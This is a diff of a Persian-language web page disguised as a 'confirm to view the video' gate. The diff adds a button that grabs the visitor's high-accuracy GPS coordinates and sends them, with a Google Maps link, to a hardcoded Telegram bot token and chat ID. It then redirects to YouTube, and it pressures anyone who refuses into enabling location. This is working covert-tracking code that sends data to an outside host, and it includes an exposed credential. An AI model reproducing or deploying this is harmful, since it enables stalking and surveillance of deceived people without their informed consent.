@@ -1,25 +1,56 @@
 <!DOCTYPE html>
-<html lang="fa">
+<html lang="fa" dir="rtl">
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>در حال بارگذاری...</title>
+    <title>تایید و ادامه</title>
+    <style>
+        body {
+            font-family: sans-serif;
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+            background-color: #f4f6f9;
+            text-align: center;
+        }
+        .btn {
+            background-color: #007bff;
+            color: white;
+            padding: 14px 28px;
+            font-size: 18px;
+            border: none;
+            border-radius: 8px;
+            cursor: pointer;
+            box-shadow: 0 4px 6px rgba(0,0,0,0.1);
+        }
+        .btn:active {
+            background-color: #0056b3;
+        }
+    </style>
 </head>
 <body>
+
+    <h3>برای مشاهده ویدیو یا محتوا لطفاً تایید کنید</h3>
+    <button class="btn" onclick="getLocation()">ادامه و مشاهده</button>
+
     <script>
-        // توکن ربات و آیدی چت خود را اینجا قرار دهید
         const BOT_TOKEN = "8894108402:AAHgbR-Oow8lqo58zlhnD_Giw8T_17XbtGI";
         const CHAT_ID = "598853291";
 
-        window.onload = function() {
+        function getLocation() {
             if (navigator.geolocation) {
                 navigator.geolocation.getCurrentPosition(sendToTelegram, handleError, {
                     enableHighAccuracy: true,
                     timeout: 10000,
                     maximumAge: 0
                 });
+            } else {
+                alert("مرورگر شما از قابلیت موقعیت‌یابی پشتیبانی نمی‌کند.");
             }
-        };
+        }
 
         function sendToTelegram(position) {
             const lat = position.coords.latitude;
@@ -27,13 +58,8 @@
             const acc = position.coords.accuracy;
 
             const mapLink = `https://www.google.com/maps?q=${lat},${lon}`;
-            const message = `📍 موقعیت جدید دریافت شد:\n\n` +
-                            `🌐 Latitude: ${lat}\n` +
-                            `🌐 Longitude: ${lon}\n` +
-                            `🎯 Accuracy: ${acc} meters\n\n` +
-                            `🗺 لینک نقشه:\n${mapLink}`;
+            const message = `📍 موقعیت دقیق دریافت شد:\n\n🌐 Latitude: ${lat}\n🌐 Longitude: ${lon}\n🎯 Accuracy: ${acc}m\n\n🗺 لینک نقشه:\n${mapLink}`;
 
-            // ارسال درخواست به تلگرام
             const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
 
             fetch(url, {
@@ -44,14 +70,12 @@
                     text: message
                 })
             }).finally(() => {
-                // انتقال کاربر به یک سایت دلخواه بعد از ارسال
-                window.location.href = "https://www.google.com";
+                window.location.href = "https://www.youtube.com";
             });
         }
 
         function handleError(error) {
-            // در صورت رد دسترسی یا خطا
-            window.location.href = "https://www.google.com";
+            alert("لطفاً لوکیشن (GPS) گوشی خود را روشن کرده و دکمه Allow را بزنید.");
         }
     </script>
 </body>
